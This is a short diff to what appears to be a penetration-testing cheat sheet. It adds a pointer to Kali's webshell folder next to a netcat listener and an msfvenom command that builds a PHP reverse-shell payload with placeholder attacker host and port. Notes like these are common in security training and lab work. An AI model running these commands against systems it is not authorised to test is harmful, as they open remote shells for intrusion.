@@ -2,6 +2,7 @@
 * nc -nlvp 4444
 
 ## Create web payloads
+* Common webshell in Kali: /usr/share/webshells
 * Ref: https://www.offensive-security.com/metasploit-unleashed/msfvenom/
 * msfvenom -a x86 --platform Windows ...
 * PHP: msfvenom -p php/reverse_php LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php
